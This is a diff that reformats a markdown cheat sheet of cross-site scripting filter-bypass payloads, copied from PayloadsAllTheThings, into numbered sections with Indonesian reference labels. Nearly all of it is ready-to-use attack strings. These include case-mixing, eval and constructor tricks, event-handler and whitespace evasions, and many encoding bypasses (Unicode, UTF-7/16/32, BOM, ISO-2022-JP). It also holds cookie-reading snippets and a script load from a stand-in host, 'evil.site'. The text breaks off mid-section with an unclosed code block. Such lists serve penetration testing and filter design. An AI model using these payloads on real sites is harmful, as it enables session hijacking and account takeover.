@@ -1,46 +1,42 @@
 # XSS Injection
 
-Source page: https://hexbrainai.com/payloads/XSS%20Injection
+---
 
-## Bypass Case Sensitive
+> Kategori: **Client-Side & Browser** · Total Bab: **93** · Sumber: https://hexbrainai.com/payloads/XSS%20Injection
+
+---
+
+## 1. Bypass Case Sensitive
 
 To bypass a case-sensitive XSS filter, you can try mixing uppercase and lowercase letters within the tags or function names.
 
-javascript
-2 lines
-Copy
-
-```
+```javascript
 <sCrIpt>alert(1)</ScRipt>
 <ScrIPt>alert(1)</ScRipT>
 ```
 
 Since many XSS filters only recognize exact lowercase or uppercase patterns, this can sometimes evade detection by tricking simple case-sensitive filters.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-case-sensitive
 
-## Bypass Tag Blacklist
+---
 
-javascript
-2 lines
-Copy
+## 2. Bypass Tag Blacklist
 
-```
+```javascript
 <script x>
 <script x>alert('XSS')<script y>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-tag-blacklist
 
-## Bypass Word Blacklist with Code Evaluation
+---
 
-javascript
-7 lines
-Copy
+## 3. Bypass Word Blacklist with Code Evaluation
 
-```
+```javascript
 eval('ale'+'rt(0)');
 Function("ale"+"rt(1)")();
 new Function`al\ert\`6\``;
@@ -50,42 +46,38 @@ Set.constructor('ale'+'rt(13)')();
 Set.constructor`al\x65rt\x2814\x29```;
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-word-blacklist-with-code-evaluation
 
-## Bypass with Incomplete HTML Tag
+---
+
+## 4. Bypass with Incomplete HTML Tag
 
 Works on IE/Firefox/Chrome/Safari
 
-javascript
-Copy
-
-```
+```javascript
 <img src='1' onerror='alert(0)' <
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-with-incomplete-html-tag
 
-## Bypass Quotes for String
+---
 
-javascript
-Copy
+## 5. Bypass Quotes for String
 
-```
+```javascript
 String.fromCharCode(88,83,83)
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-quotes-for-string
 
-## Bypass Quotes in Script Tag
+---
 
-javascript
-6 lines
-Copy
+## 6. Bypass Quotes in Script Tag
 
-```
+```javascript
 http://localhost/bla.php?test=</script><script>alert(1)</script>
 <html>
   <script>
@@ -94,183 +86,200 @@ http://localhost/bla.php?test=</script><script>alert(1)</script>
 </html>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-quotes-in-script-tag
 
-## Bypass Quotes in Mousedown Event
+---
+
+## 7. Bypass Quotes in Mousedown Event
 
 You can bypass a single quote with ' in an on mousedown event handler
 
-javascript
-Copy
-
-```
+```javascript
 <a href="" onmousedown="var name = '&#39;;alert(1)//'; alert('smthg')">Link</a>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-quotes-in-mousedown-event
 
-## Bypass Dot Filter
+---
 
-javascript
-Copy
+## 8. Bypass Dot Filter
 
-```
+```javascript
 <script>window['alert'](document['domain'])</script>
 ```
 
-Convert IP address into decimal format: IE.
-http://192.168.1.1
-==
-http://3232235777
+Convert IP address into decimal format: IE. `http://192.168.1.1` == `http://3232235777`
 
-javascript
-Copy
-
-```
+```javascript
 <script>eval(atob("YWxlcnQoZG9jdW1lbnQuY29va2llKQ=="))<script>
 ```
 
-Base64 encoding your XSS payload with Linux command: IE.
-echo -n "alert(document.cookie)" | base64
-==
-YWxlcnQoZG9jdW1lbnQuY29va2llKQ==
+Base64 encoding your XSS payload with Linux command: IE. `echo -n "alert(document.cookie)" | base64` == `YWxlcnQoZG9jdW1lbnQuY29va2llKQ==`
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-dot-filter
 
-## Bypass Parenthesis for String
+---
 
-javascript
-2 lines
-Copy
+## 9. Bypass Parenthesis for String
 
-```
+```javascript
 alert`1`
 setTimeout`alert\u0028document.domain\u0029`;
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-parenthesis-for-string
 
-## Bypass Parenthesis and Semi Colon
+---
 
-- From @garethheyes javascript 3 lines Copy 1 2 3 <script>onerror=alert; throw 1337 </script> < script > {onerror=alert} throw 1337 </ script > < script > throw onerror=alert, 'some string' , 123 , 'haha' </ script >
-- From @terjanq javascript Copy <script> throw /a/ , Uncaught = 1 ,g=alert,a= URL + 0 ,onerror= eval , /1/g +a[ 12 ]+[ 1337 ]+a[ 13 ]</script>
-- From @cgvwzq javascript Copy <script> TypeError . prototype . name = '=/' , 0 [onerror= eval ][ '/-alert(1)//' ]</script>
+## 10. Bypass Parenthesis and Semi Colon
 
-Sources:
+- From @garethheyes
+  ```javascript
+  <script>onerror=alert;throw 1337</script>
+  <script>{onerror=alert}throw 1337</script>
+  <script>throw onerror=alert,'some string',123,'haha'</script>
+  ```
+- From @terjanq
+  ```javascript
+  <script>throw/a/,Uncaught=1,g=alert,a=URL+0,onerror=eval,/1/g+a[12]+[1337]+a[13]</script>
+  ```
+- From @cgvwzq
+  ```javascript
+  <script>TypeError.prototype.name ='=/',0[onerror=eval]['/-alert(1)//']</script>
+  ```
+
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-parenthesis-and-semi-colon
 
-## Bypass onxxxx Blacklist
+---
 
-- Use less known tag html 2 lines Copy 1 2 < object onafterscriptexecute = confirm(0) > < object onbeforescriptexecute = confirm(0) >
-- Bypass onxxx= filter with a null byte/vertical tab/Carriage Return/Line Feed html 4 lines Copy 1 2 3 4 < img src = '1' onerror \ x00 = alert(0) /> < img src = '1' onerror \ x0b = alert(0) /> < img src = '1' onerror \ x0d = alert(0) /> < img src = '1' onerror \ x0a = alert(0) />
-- Bypass onxxx= filter with a '/' javascript Copy <img src= '1' onerror/= alert ( 0 ) />
+## 11. Bypass onxxxx Blacklist
 
-Sources:
+- Use less known tag
+  ```html
+  <object onafterscriptexecute=confirm(0)>
+  <object onbeforescriptexecute=confirm(0)>
+  ```
+- Bypass onxxx= filter with a null byte/vertical tab/Carriage Return/Line Feed
+  ```html
+  <img src='1' onerror\x00=alert(0) />
+  <img src='1' onerror\x0b=alert(0) />
+  <img src='1' onerror\x0d=alert(0) />
+  <img src='1' onerror\x0a=alert(0) />
+  ```
+- Bypass onxxx= filter with a '/'
+  ```javascript
+  <img src='1' onerror/=alert(0) />
+  ```
+
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-onxxxx-blacklist
 
-## Bypass Space Filter
+---
 
-- Bypass space filter with "/" javascript Copy <img/src= '1' /onerror= alert ( 0 )>
-- Bypass space filter with 0x0c/^L or 0x0d/^M or 0x0a/^J or 0x09/^I html Copy < svg onload = alert(1) >
+## 12. Bypass Space Filter
 
-ps1
-3 lines
-Copy
+- Bypass space filter with "/"
+  ```javascript
+  <img/src='1'/onerror=alert(0)>
+  ```
+- Bypass space filter with `0x0c/^L` or `0x0d/^M` or `0x0a/^J` or `0x09/^I`
+  ```html
+  <svgonload=alert(1)>
+  ```
 
-```
+```shell
 $ echo "<svg^Lonload^L=^Lalert(1)^L>" | xxd
 00000000: 3c73 7667 0c6f 6e6c 6f61 640c 3d0c 616c  <svg.onload.=.al
 00000010: 6572 7428 3129 0c3e 0a                   ert(1).>.
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-space-filter
 
-## Bypass Email Filter
+---
 
-- RFC0822 compliant javascript Copy "><svg/onload=confirm(1)>" @x. y
-- RFC5322 compliant javascript Copy xss@example. com ( < img src = 'x' onerror = 'alert(document.location)' > )
+## 13. Bypass Email Filter
 
-Sources:
+- [RFC0822 compliant](http://sphinx.mythic-beasts.com/~pdw/cgi-bin/emailvalidate)
+  ```javascript
+  "><svg/onload=confirm(1)>"@x.y
+  ```
+- [RFC5322 compliant](https://0dave.ch/posts/rfc5322-fun/)
+  ```javascript
+  xss@example.com(<img src='x' onerror='alert(document.location)'>)
+  ```
+
+**Referensi:**
 - http://sphinx.mythic-beasts.com/~pdw/cgi-bin/emailvalidate
 - https://0dave.ch/posts/rfc5322-fun/
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-email-filter
 
-## Bypass Tel URI Filter
+---
 
-At least 2 RFC mention the
-;phone-context=
-descriptor:
+## 14. Bypass Tel URI Filter
 
-- RFC3966 - The tel URI for Telephone Numbers
-- RFC2806 - URLs for Telephone Calls
+At least 2 RFC mention the `;phone-context=` descriptor:
 
-javascript
-Copy
+- [RFC3966 - The tel URI for Telephone Numbers](https://www.ietf.org/rfc/rfc3966.txt)
+- [RFC2806 - URLs for Telephone Calls](https://www.ietf.org/rfc/rfc2806.txt)
 
-```
+```javascript
 +330011223344;phone-context=<script>alert(0)</script>
 ```
 
-Sources:
+**Referensi:**
 - https://www.ietf.org/rfc/rfc3966.txt
 - https://www.ietf.org/rfc/rfc2806.txt
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-tel-uri-filter
 
-## Bypass Document Blacklist
+---
 
-javascript
-2 lines
-Copy
+## 15. Bypass Document Blacklist
 
-```
+```javascript
 <div id = "x"></div><script>alert(x.parentNode.parentNode.parentNode.location)</script>
 window["doc"+"ument"]
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-document-blacklist
 
-## Bypass document.cookie Blacklist
+---
+
+## 16. Bypass document.cookie Blacklist
 
 This is another way to access cookies on Chrome, Edge, and Opera. Replace COOKIE NAME with the cookie you are after. You may also investigate the getAll() method if that suits your requirements.
 
-javascript
-Copy
-
-```
+```javascript
 window.cookieStore.get('COOKIE NAME').then((cookieValue)=>{alert(cookieValue.value);});
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-documentcookie-blacklist
 
-## Bypass using Javascript Inside a String
+---
 
-javascript
-3 lines
-Copy
+## 17. Bypass using Javascript Inside a String
 
-```
+```javascript
 <script>
 foo="text </script><script>alert(1)</script>";
 </script>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-javascript-inside-a-string
 
-## Bypass using an Alternate Way to Redirect
+---
 
-javascript
-5 lines
-Copy
+## 18. Bypass using an Alternate Way to Redirect
 
-```
+```javascript
 location="http://google.com"
 document.location = "http://google.com"
 document.location.href="http://google.com"
@@ -278,20 +287,16 @@ window.location.assign("http://google.com")
 window['location']['href']="http://google.com"
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-an-alternate-way-to-redirect
 
-## Bypass using an Alternate Way to Execute an Alert
+---
 
-From
-@brutelogic
-tweet.
+## 19. Bypass using an Alternate Way to Execute an Alert
 
-javascript
-14 lines
-Copy
+From [@brutelogic](https://twitter.com/brutelogic/status/965642032424407040) tweet.
 
-```
+```javascript
 window['alert'](0)
 parent['alert'](1)
 self['alert'](2)
@@ -308,30 +313,18 @@ content['alert'](6)
 [12].forEach(alert);
 ```
 
-From
-@theMiddle
-- Using global variables
+From [@theMiddle](https://www.secjuice.com/bypass-xss-filters-using-javascript-global-variables/) - Using global variables
 
-The Object.keys() method returns an array of a given object's own property names, in the same order as we get with a normal loop. That's means that we can access any JavaScript function by using its
-index number instead the function name
-.
+The Object.keys() method returns an array of a given object's own property names, in the same order as we get with a normal loop. That's means that we can access any JavaScript function by using its **index number instead the function name**.
 
-javascript
-2 lines
-Copy
-
-```
+```javascript
 c=0; for(i in self) { if(i == "alert") { console.log(c); } c++; }
 // 5
 ```
 
 Then calling alert is :
 
-javascript
-3 lines
-Copy
-
-```
+```javascript
 Object.keys(self)[5]
 // "alert"
 self[Object.keys(self)[5]]("1") // alert("1")
@@ -339,11 +332,7 @@ self[Object.keys(self)[5]]("1") // alert("1")
 
 We can find "alert" with a regular expression like ^a[rel]+t$ :
 
-javascript
-5 lines
-Copy
-
-```
+```javascript
 //bind function alert on new function a()
 a=()=>{c=0;for(i in self){if(/^a[rel]+t$/.test(i)){return c}c++}} 
 
@@ -353,37 +342,22 @@ self[Object.keys(self)[a()]]("1") // alert("1")
 
 Oneliner:
 
-javascript
-Copy
-
-```
+```javascript
 a=()=>{c=0;for(i in self){if(/^a[rel]+t$/.test(i)){return c}c++}};self[Object.keys(self)[a()]]("1")
 ```
 
-From
-@quanyang
-tweet.
+From [@quanyang](https://twitter.com/quanyang/status/1078536601184030721) tweet.
 
-javascript
-4 lines
-Copy
-
-```
+```javascript
 prompt`${document.domain}`
 document.location='java\tscript:alert(1)'
 document.location='java\rscript:alert(1)'
 document.location='java\tscript:alert(1)'
 ```
 
-From
-@404death
-tweet.
+From [@404death](https://twitter.com/404death/status/1011860096685502464) tweet.
 
-javascript
-20 lines
-Copy
-
-```
+```javascript
 eval('ale'+'rt(0)');
 Function("ale"+"rt(1)")();
 new Function`al\ert\`6\``;
@@ -408,11 +382,7 @@ Set.constructor`al\x65rt\x2814\x29```;
 
 Bypass using an alternate way to trigger an alert
 
-javascript
-17 lines
-Copy
-
-```
+```javascript
 var i = document.createElement("iframe");
 i.onload = function(){
   i.contentWindow.alert(1);
@@ -432,54 +402,44 @@ XSSObject.proxy = function (obj, name, report_function_name, exec_original) {
 XSSObject.proxy(window, 'alert', 'window.alert', false);
 ```
 
-Sources:
+**Referensi:**
 - https://twitter.com/brutelogic/status/965642032424407040
 - https://www.secjuice.com/bypass-xss-filters-using-javascript-global-variables/
 - https://twitter.com/quanyang/status/1078536601184030721
 - https://twitter.com/404death/status/1011860096685502464
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-an-alternate-way-to-execute-an-alert
 
-## Bypass ">" using Nothing
+---
+
+## 20. Bypass ">" using Nothing
 
 There is no need to close the tags, the browser will try to fix it.
 
-javascript
-Copy
-
-```
+```javascript
 <svg onload=alert(1)//
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-nothing
 
-## Bypass "<" and ">" using ＜ and ＞
+---
 
-Use Unicode characters
-U+FF1C
-and
-U+FF1E
-, refer to
-Bypass using Unicode
-for more.
+## 21. Bypass "<" and ">" using ＜ and ＞
 
-javascript
-Copy
+Use Unicode characters `U+FF1C` and `U+FF1E`, refer to Bypass using Unicode for more.
 
-```
+```javascript
 ＜script/src=//evil.site/poc.js＞
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-and-using-and
 
-## Bypass ";" using Another Character
+---
 
-javascript
-15 lines
-Copy
+## 22. Bypass ";" using Another Character
 
-```
+```javascript
 'te' * alert('*') * 'xt';
 'te' / alert('/') / 'xt';
 'te' % alert('%') % 'xt';
@@ -497,157 +457,134 @@ Copy
 'te' instanceof alert('instanceof') instanceof 'xt';
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-another-character
 
-## Bypass using Missing Charset Header
+---
 
-Requirements
-:
+## 23. Bypass using Missing Charset Header
 
-- Server header missing charset : Content-Type: text/html
+**Requirements**:
 
-Sources:
+- Server header missing `charset`: `Content-Type: text/html`
+
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-missing-charset-header
 
-## Bypass using Missing Charset Header > ISO-2022-JP
+---
+
+## 24. Bypass using Missing Charset Header > ISO-2022-JP
 
 ISO-2022-JP uses escape characters to switch between several character sets.
 
 | Escape | Encoding |
 | --- | --- |
-| \x1B (B | ASCII |
-| \x1B (J | JIS X 0201 1976 |
-| \x1B $@ | JIS X 0208 1978 |
-| \x1B $B | JIS X 0208 1983 |
+| `\x1B (B` | ASCII |
+| `\x1B (J` | JIS X 0201 1976 |
+| `\x1B $@` | JIS X 0208 1978 |
+| `\x1B $B` | JIS X 0208 1983 |
 
-Using the
-code table
-, we can find multiple characters that will be transformed when switching from
-ASCII
-to
-JIS X 0201 1976
-.
+Using the [code table](https://en.wikipedia.org/wiki/JIS_X_0201#Codepage_layout), we can find multiple characters that will be transformed when switching from **ASCII** to **JIS X 0201 1976**.
 
 | Hex | ASCII | JIS X 0201 1976 |
 | --- | --- | --- |
-| 0x5c | \ | ¥ |
-| 0x7e | ~ | ‾ |
+| 0x5c | `\` | `¥` |
+| 0x7e | `~` | `‾` |
 
-Example
-:
+**Example**:
 
-Use
-%1b(J
-to force convert a
-\'
-(ascii) in to
-¥'
-(JIS X 0201 1976), unescaping the quote.
+Use `%1b(J` to force convert a `\'` (ascii) in to `¥'` (JIS X 0201 1976), unescaping the quote.
 
-Payload:
-search=%1b(J&lang=en";alert(1)//
+Payload: `search=%1b(J&lang=en";alert(1)//`
 
-Sources:
+**Referensi:**
 - https://en.wikipedia.org/wiki/JIS_X_0201#Codepage_layout
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#iso-2022-jp
 
-## Bypass using HTML Encoding
+---
 
-javascript
-3 lines
-Copy
+## 25. Bypass using HTML Encoding
 
-```
+```javascript
 %26%2397;lert(1)
 &#97;&#108;&#101;&#114;&#116;
 ></script><svg onload=%26%2397%3B%26%23108%3B%26%23101%3B%26%23114%3B%26%23116%3B(document.domain)>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-html-encoding
 
-## Bypass using Katakana
+---
 
-Using the
-aemkei/Katakana
-library.
+## 26. Bypass using Katakana
 
-javascript
-Copy
+Using the [aemkei/Katakana](https://github.com/aemkei/katakana.js) library.
 
-```
+```javascript
 javascript:([,ウ,,,,ア]=[]+{},[ネ,ホ,ヌ,セ,,ミ,ハ,ヘ,,,ナ]=[!!ウ]+!ウ+ウ.ウ)[ツ=ア+ウ+ナ+ヘ+ネ+ホ+ヌ+ア+ネ+ウ+ホ][ツ](ミ+ハ+セ+ホ+ネ+'(-~ウ)')()
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/aemkei/katakana.js
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-katakana
 
-## Bypass using Cuneiform
+---
 
-javascript
-4 lines
-Copy
+## 27. Bypass using Cuneiform
 
-```
+```javascript
 𒀀='',𒉺=!𒀀+𒀀,𒀃=!𒉺+𒀀,𒇺=𒀀+{},𒌐=𒉺[𒀀++],
 𒀟=𒉺[𒈫=𒀀],𒀆=++𒈫+𒀀,𒁹=𒇺[𒈫+𒀆],𒉺[𒁹+=𒇺[𒀀]
 +(𒉺.𒀃+𒇺)[𒀀]+𒀃[𒀆]+𒌐+𒀟+𒉺[𒈫]+𒁹+𒌐+𒇺[𒀀]
 +𒀟][𒁹](𒀃[𒀀]+𒀃[𒈫]+𒉺[𒀆]+𒀟+𒌐+"(𒀀)")()
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-cuneiform
 
-## Bypass using Lontara
+---
 
-javascript
-Copy
+## 28. Bypass using Lontara
 
-```
+```javascript
 ᨆ='',ᨊ=!ᨆ+ᨆ,ᨎ=!ᨊ+ᨆ,ᨂ=ᨆ+{},ᨇ=ᨊ[ᨆ++],ᨋ=ᨊ[ᨏ=ᨆ],ᨃ=++ᨏ+ᨆ,ᨅ=ᨂ[ᨏ+ᨃ],ᨊ[ᨅ+=ᨂ[ᨆ]+(ᨊ.ᨎ+ᨂ)[ᨆ]+ᨎ[ᨃ]+ᨇ+ᨋ+ᨊ[ᨏ]+ᨅ+ᨇ+ᨂ[ᨆ]+ᨋ][ᨅ](ᨎ[ᨆ]+ᨎ[ᨏ]+ᨊ[ᨃ]+ᨋ+ᨇ+"(ᨆ)")()
 ```
 
-More alphabets on
-aem1k.com/aurebesh.js
+More alphabets on [aem1k.com/aurebesh.js](http://aem1k.com/aurebesh.js/)
 
-Sources:
+**Referensi:**
 - http://aem1k.com/aurebesh.js/
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-lontara
 
-## Bypass using ECMAScript6
+---
 
-html
-Copy
+## 29. Bypass using ECMAScript6
 
-```
+```html
 <script>alert&DiacriticalGrave;1&DiacriticalGrave;</script>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-ecmascript6
 
-## Bypass using Octal encoding
+---
 
-javascript
-Copy
+## 30. Bypass using Octal encoding
 
-```
+```javascript
 javascript:'\74\163\166\147\40\157\156\154\157\141\144\75\141\154\145\162\164\50\61\51\76'
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-octal-encoding
 
-## Bypass using Unicode
+---
+
+## 31. Bypass using Unicode
 
 This payload takes advantage of Unicode escape sequences to obscure the JavaScript function
 
-html
-Copy
-
-```
+```html
 <script>\u0061\u006C\u0065\u0072\u0074(1)</script>
 ```
 
@@ -655,29 +592,24 @@ It uses Unicode escape sequences to represent characters.
 
 | Unicode | ASCII |
 | --- | --- |
-| \u0061 | a |
-| \u006C | l |
-| \u0065 | e |
-| \u0072 | r |
-| \u0074 | t |
+| `\u0061` | a |
+| `\u006C` | l |
+| `\u0065` | e |
+| `\u0072` | r |
+| `\u0074` | t |
 
 Same thing with these Unicode characters.
 
 | Unicode (UTF-8 encoded) | Unicode Name | ASCII | ASCII Name |
 | --- | --- | --- | --- |
-| \uFF1C (%EF%BC%9C) | FULLWIDTH LESS­THAN SIGN | < | LESS­THAN |
-| \uFF1E (%EF%BC%9E) | FULLWIDTH GREATER­THAN SIGN | > | GREATER­THAN |
-| \u02BA (%CA%BA) | MODIFIER LETTER DOUBLE PRIME | " | QUOTATION MARK |
-| \u02B9 (%CA%B9) | MODIFIER LETTER PRIME | ' | APOSTROPHE |
+| `\uFF1C` (%EF%BC%9C) | FULLWIDTH LESS­THAN SIGN | < | LESS­THAN |
+| `\uFF1E` (%EF%BC%9E) | FULLWIDTH GREATER­THAN SIGN | > | GREATER­THAN |
+| `\u02BA` (%CA%BA) | MODIFIER LETTER DOUBLE PRIME | " | QUOTATION MARK |
+| `\u02B9` (%CA%B9) | MODIFIER LETTER PRIME | ' | APOSTROPHE |
 
-An example payload could be
-ʺ＞＜svg onload=alert(/XSS/)＞/
-, which would look like that after being URL encoded:
+An example payload could be `ʺ＞＜svg onload=alert(/XSS/)＞/`, which would look like that after being URL encoded:
 
-javascript
-Copy
-
-```
+```javascript
 %CA%BA%EF%BC%9E%EF%BC%9Csvg%20onload=alert%28/XSS/%29%EF%BC%9E/
 ```
 
@@ -685,44 +617,37 @@ When Unicode characters are converted to another case, they might bypass a filte
 
 | Unicode | Transform | Character |
 | --- | --- | --- |
-| İ (%c4%b0) | toLowerCase() | i |
-| ı (%c4%b1) | toUpperCase() | I |
-| ſ (%c5%bf) | toUpperCase() | S |
-| K (%E2%84) | toLowerCase() | k |
+| `İ` (%c4%b0) | `toLowerCase()` | i |
+| `ı` (%c4%b1) | `toUpperCase()` | I |
+| `ſ` (%c5%bf) | `toUpperCase()` | S |
+| `K` (%E2%84) | `toLowerCase()` | k |
 
 The following payloads become valid HTML tags after being converted.
 
-html
-2 lines
-Copy
-
-```
+```html
 <ſvg onload=... >
 <ıframe id=x onload=>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-unicode
 
-## Bypass using UTF-7
+---
 
-javascript
-Copy
+## 32. Bypass using UTF-7
 
-```
+```javascript
 +ADw-img src=+ACI-1+ACI- onerror=+ACI-alert(1)+ACI- /+AD4-
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-utf-7
 
-## Bypass using UTF-8
+---
 
-javascript
-6 lines
-Copy
+## 33. Bypass using UTF-8
 
-```
+```javascript
 < = %C0%BC = %E0%80%BC = %F0%80%80%BC
 > = %C0%BE = %E0%80%BE = %F0%80%80%BE
 ' = %C0%A7 = %E0%80%A7 = %F0%80%80%A7
@@ -731,45 +656,39 @@ Copy
 ' = %CA%B9
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-utf-8
 
-## Bypass using UTF-16be
+---
 
-javascript
-2 lines
-Copy
+## 34. Bypass using UTF-16be
 
-```
+```javascript
 %00%3C%00s%00v%00g%00/%00o%00n%00l%00o%00a%00d%00=%00a%00l%00e%00r%00t%00(%00)%00%3E%00
 \x00<\x00s\x00v\x00g\x00/\x00o\x00n\x00l\x00o\x00a\x00d\x00=\x00a\x00l\x00e\x00r\x00t\x00(\x00)\x00>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-utf-16be
 
-## Bypass using UTF-32
+---
 
-javascript
-Copy
+## 35. Bypass using UTF-32
 
-```
+```javascript
 %00%00%00%00%00%3C%00%00%00s%00%00%00v%00%00%00g%00%00%00/%00%00%00o%00%00%00n%00%00%00l%00%00%00o%00%00%00a%00%00%00d%00%00%00=%00%00%00a%00%00%00l%00%00%00e%00%00%00r%00%00%00t%00%00%00(%00%00%00)%00%00%00%3E
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-utf-32
 
-## Bypass using BOM
+---
 
-Byte Order Mark (The page must begin with the BOM character.)
-BOM character allows you to override charset of the page
+## 36. Bypass using BOM
 
-javascript
-9 lines
-Copy
+Byte Order Mark (The page must begin with the BOM character.) BOM character allows you to override charset of the page
 
-```
+```javascript
 BOM Character for UTF-16 Encoding:
 Big Endian : 0xFE 0xFF
 Little Endian : 0xFF 0xFE
@@ -781,39 +700,92 @@ Little Endian : 0xFF 0xFE 0x00 0x00
 XSS : %00%00%fe%ff%00%00%00%3C%00%00%00s%00%00%00v%00%00%00g%00%00%00/%00%00%00o%00%00%00n%00%00%00l%00%00%00o%00%00%00a%00%00%00d%00%00%00=%00%00%00a%00%00%00l%00%00%00e%00%00%00r%00%00%00t%00%00%00(%00%00%00)%00%00%00%3E
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-bom
 
-## Bypass using JSfuck
+---
 
-Bypass using
-jsfuck
+## 37. Bypass using JSfuck
 
-javascript
-Copy
+Bypass using [jsfuck](http://www.jsfuck.com/)
 
-```
+```javascript
